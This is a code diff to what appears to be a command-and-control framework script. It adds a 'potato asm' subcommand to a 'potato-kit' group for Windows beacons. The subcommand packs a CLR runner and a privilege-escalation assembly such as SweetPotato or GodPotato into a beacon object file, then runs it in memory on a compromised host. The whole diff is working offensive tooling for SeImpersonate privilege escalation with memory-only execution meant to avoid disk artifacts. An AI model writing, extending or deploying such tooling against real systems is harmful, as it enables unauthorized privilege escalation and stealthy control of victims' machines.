@@ -106,8 +106,24 @@ _c_up.setPreHook(function (id, cmdline, parsed_json) {
     ax.execute_alias(id, cmdline, 'execute bof "' + bof + '" ' + p, "Task: potato up " + name + " (in-memory)");
 });
 
+// ---------- .NET 程序集内存执行（SweetPotato / GodPotato，CLR 托管）----------
+var _c_asm = ax.create_command("asm", "Run a .NET assembly in memory (CLR hosted)", "potato asm SweetPotato -c whoami");
+_c_asm.addArgString("exe", true);
+_c_asm.addArgString("args", false);
+_c_asm.setPreHook(function (id, cmdline, parsed_json) {
+    var name = parsed_json["exe"];
+    var args = parsed_json["args"] || "";
+    var path = kitDir() + "bin/upstream/" + name + "." + ax.arch(id) + ".exe";
+    var runner = kitDir() + "bin/ClrRunner.dll";
+    if (!ax.file_exists(path)) { ax.console_message(id, "missing assembly: " + path, "error"); return; }
+    if (!ax.file_exists(runner)) { ax.console_message(id, "missing ClrRunner.dll: " + runner, "error"); return; }
+    var p = ax.bof_pack("bytes,bytes,wstr", [ax.encode_file("base64", runner), ax.encode_file("base64", path), args]);
+    var bof = kitDir() + "bin/clr_run." + ax.arch(id) + ".o";
+    ax.execute_alias(id, cmdline, 'execute bof "' + bof + '" ' + p, "Task: potato asm " + name + " (CLR, in-memory)");
+});
+
 var cmd_potato = ax.create_command("potato", "SeImpersonate potato family (memory-only BOF)");
-cmd_potato.addSubCommands([_c_selftest, _c_token, _c_run, _c_efs, _c_up, _c_dcom]);
+cmd_potato.addSubCommands([_c_selftest, _c_token, _c_run, _c_efs, _c_up, _c_asm, _c_dcom]);
 
 var group_potato = ax.create_commands_group("potato-kit", [cmd_potato]);
 ax.register_commands_group(group_potato, ["beacon"], ["windows"], []);
